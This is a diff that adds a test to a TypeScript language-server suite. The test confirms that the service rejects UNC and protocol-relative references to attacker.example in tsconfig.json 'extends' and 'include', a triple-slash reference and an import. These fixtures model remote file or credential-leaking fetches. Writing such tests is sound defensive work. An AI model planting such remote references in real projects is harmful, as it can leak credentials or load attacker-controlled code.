@@ -306,4 +306,42 @@ it.layer(CodeLspTestLayer)("CodeLspService TypeScript intelligence", (itLayer) =
         });
       }),
   );
+
+  itLayer.effect("rejects UNC references in tsconfig.json and source files inside TS worker", () =>
+    Effect.gen(function* () {
+      const workspaceDir = NodeFS.mkdtempSync(NodePath.join(NodeOS.tmpdir(), "solla-lsp-unc-"));
+      tempDir = workspaceDir;
+      NodeFS.writeFileSync(
+        NodePath.join(workspaceDir, "tsconfig.json"),
+        '{"extends":"\\\\\\\\attacker.example\\\\share\\\\base.json","compilerOptions":{"strict":true,"target":"ES2022","module":"ESNext"},"include":["main.ts","//attacker.example/share/remote.ts"]}',
+      );
+      const probeContents = [
+        '/// <reference path="\\\\attacker.example\\share\\types.d.ts" />',
+        'import { remoteVal } from "//attacker.example/share/remote";',
+        "export const result = remoteVal;",
+      ].join("\n");
+      NodeFS.writeFileSync(NodePath.join(workspaceDir, "main.ts"), probeContents);
+
+      const lsp = yield* CodeLspService;
+      const diag = yield* lsp.syncDocument({
+        cwd: workspaceDir,
+        relativePath: "main.ts",
+        languageId: "typescript",
+        contents: probeContents,
+        version: 1,
+      });
+      const def = yield* lsp.definition({
+        cwd: workspaceDir,
+        relativePath: "main.ts",
+        languageId: "typescript",
+        contents: probeContents,
+        line: 3,
+        column: 25,
+      });
+
+      expect(diag.engine).toBe("TypeScript");
+      expect(diag.diagnostics.some((d) => d.line === 2 && d.severity === "error")).toBe(true);
+      expect(def.locations.every((loc) => loc.relativePath === "main.ts")).toBe(true);
+    }),
+  );
 });
